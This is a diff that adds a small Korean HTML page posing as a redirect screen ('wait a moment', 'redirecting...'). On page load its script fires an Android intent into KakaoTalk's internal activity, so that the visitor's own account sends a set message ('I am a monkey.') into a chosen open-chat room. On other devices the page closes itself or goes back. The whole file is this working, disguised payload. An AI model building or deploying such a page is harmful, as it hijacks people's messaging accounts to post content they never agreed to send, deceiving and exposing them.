@@ -1,0 +1,45 @@
+<!DOCTYPE html>
+<html lang="ko">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>잠시만요</title>
+</head>
+<body>
+<p>이동 중입니다...</p>
+<script>
+// ---- 설정 ------------------------------------------------------------
+// TEXT: 버튼을 누른 사람 계정으로 보내질 메시지
+// SHORTCUT_ID: 대상 오픈채팅 방의 shortcut ID (숫자)
+// PACKAGE: 카톡 패키지명. 공식 = com.kakao.talk
+var TEXT = "나는 원숭이다.";
+var SHORTCUT_ID = "18501256728367444";
+var PACKAGE = "com.kakao.talk";
+// ---------------------------------------------------------------------
+
+function go() {
+  var intent =
+    "intent://force#Intent;" +
+    "action=android.intent.action.SEND;" +
+    "type=text/x-kakaotalk;" +
+    "package=" + PACKAGE + ";" +
+    "component=" + PACKAGE + "/com.kakao.talk.activity.RecentExcludeIntentFilterActivity;" +
+    "S.android.intent.extra.TEXT=" + encodeURIComponent(TEXT) + ";" +
+    "S.android.intent.extra.shortcut.ID=" + encodeURIComponent(SHORTCUT_ID) + ";" +
+    "end";
+
+  // 카톡 인앱브라우저(안드로이드)에서는 intent:// 로 이동하면 카톡이 열리면서 창이 닫힌다.
+  if (/Android/i.test(navigator.userAgent)) {
+    location.href = intent;
+  } else {
+    try { window.close(); } catch (e) {}
+    setTimeout(function () { history.back(); }, 100);
+  }
+}
+
+window.onload = function () {
+  setTimeout(go, 10);
+};
+</script>
+</body>
+</html>
